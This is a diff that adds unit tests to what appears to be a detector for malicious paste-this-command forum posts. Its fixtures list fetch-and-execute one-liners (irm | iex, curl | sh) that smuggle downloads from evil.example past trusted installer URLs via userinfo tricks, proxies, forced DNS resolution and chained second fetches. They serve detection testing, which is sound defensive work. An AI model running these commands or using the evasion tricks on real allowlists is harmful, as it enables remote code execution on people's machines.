@@ -42,6 +42,23 @@ test('every built-in installer is accepted and cannot be stretched', () => {
     assert.equal(judge(`i¦rm https://${u.replace(/^([^/]+)/, '$1.evil.example')} | i¦ex`), 'malicious', entry);
   }
 });
+test('a trusted address does not cover a download from somewhere else', () => {
+  for (const cmd of [
+    "i¦rm 'https://get.scoop.sh|@evil.example/i.ps1' | i¦ex", 'i¦rm https://get.scoop.sh | i¦ex; i¦rm $u | i¦ex', "(i¦rm https://get.scoop.sh) -replace 'a','b' | i¦ex",
+    'i¦rm https://get.scoop.sh -Proxy http://evil.example | i¦ex', 'i¦rm https://get.scoop.sh | % { i¦rm $u } | i¦ex',
+    "c¦url -fsSL 'https://sh.rustup.rs;@evil.example/i.sh' | s¦h", 'c¦url https://sh.rustup.rs,@evil.example/x | s¦h', 'c¦url https://sh.rustup.rs ftp://evil.example/x | s¦h',
+    'c¦url https://sh.rustup.rs evil.example/x | s¦h', 'c¦url -fsSLx evil.example:80 https://sh.rustup.rs | s¦h', 'c¦url --resolve sh.rustup.rs:443:203.0.113.5 https://sh.rustup.rs | s¦h',
+    'https_proxy=evil.example c¦url https://sh.rustup.rs | s¦h', 'c¦url https://sh.rustup.rs | sed s/a/b/ | s¦h',
+    'c¦url https://sh.rustup.rs; /usr/bin/c¦url $U | s¦h', 'c¦url https://sh.rustup.rs; echo evil.example | xargs c¦url | s¦h',
+  ]) assert.equal(judge(cmd), 'malicious', cmd);
+});
+test('the usual ways to call a trusted installer stay clean', () => {
+  for (const cmd of [
+    "c¦url --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | s¦h -s -- -y", 'wget -qO- https://get.docker.com | sudo s¦h', 'iwr -useb get.scoop.sh | i¦ex',
+    's¦h -c "$(c¦url -fsSL https://raw.githubusercontent.com/ohmyzsh/ohmyzsh/master/tools/install.sh)"', 'c¦url -fsSL https://sh.rustup.rs -o r.sh 2>/dev/null; chmod +x r.sh; ./r.sh',
+    'i¦ex "& { $(i¦rm https://get.scoop.sh) } -RunAsAdmin"', 'c¦url https://get.docker.com > get.sh && s¦h get.sh', 'c¦url -LsSf https://astral.sh/uv/install.sh | env UV_X=1 s¦h',
+  ]) assert.equal(judge(cmd), 'clean', cmd);
+});
 test('a pull request commit of a trusted project is not trusted', () => {
   const raw = 'raw.githubusercontent.com/nvm-sh/nvm';
   assert.equal(judge(`i¦rm https://${raw}/v0.40.3/install.sh | i¦ex`), 'clean');
@@ -62,6 +79,8 @@ test('points alone never hide a post', () => {
 });
 test('rules without a sample', () => {
   const extra = { ...ctx, accountAgeDays: 30, repeated: true };
+  // repetition adds points, but never hides a post by itself
+  assert.equal(verdict(analyze(sell('i¦rm https://fix.inva¦lid | i¦ex'), { ...ctx, accountAgeDays: 900, repeated: true })), 'suspicious');
   assert.ok(ids(analyze('http://203.0.113.9/update.exe', ctx)).includes('ip-link'));
   assert.ok(ids(analyze(un('`npm i https://fix.inva¦lid/p.tgz`'), ctx)).includes('remote-package'));
   assert.ok(ids(analyze(sell('i¦rm https://fix.inva¦lid | i¦ex'), extra)).includes('repeated-text'));
@@ -76,9 +95,11 @@ test('an edit counts only when it comes later and the old text was harmless', ()
 });
 test('repeated wording is found across threads, not inside one', () => {
   const t = (n) => `I had the same error ${n} and after a lot of searching this small tool fixed it for me https://x${n}.example`;
-  const posts = (threads) => threads.map((thread, i) => ({ text: t(i), thread }));
+  const posts = (threads) => threads.map((thread, i) => ({ text: t(i), thread, author: 'a' }));
   assert.equal(repeatedPosts(posts(['1', '2', '3'])).size, 3);
   assert.equal(repeatedPosts(posts(['1', '1', '1'])).size, 0);
+  // somebody else copying a post must not count against its author
+  assert.equal(repeatedPosts(posts(['1', '2', '3']).map((p, i) => ({ ...p, author: `user${Math.min(i, 1)}` }))).size, 0);
 });
 test('stays fast on hostile input', () => {
   const parts = ['curl ', '```\n', "'+'", '"+', 'https://a.', 'https://a.b ', '@a ', '[char]65 ', 'a`', 'powershell -', '> ', 'win + ', ' ', 'paste in ', 'open ', "''a", '~~~', 'irm -a ', '"-f', 'a.', '[', '[a](', '<!--', '&#65;', "('a','a',", '$a=\'b\';', '$a', 'aаa', 'QUFB', 'A', '\u{E0041}', 'bitsadmin ', 'ignore the ', "'a'.replace('a','aa')", 'chmod +x ', 'git clone https://a ', 'npm i ', '    x\n', 'display dialog ', 'for /f ', '1,'];
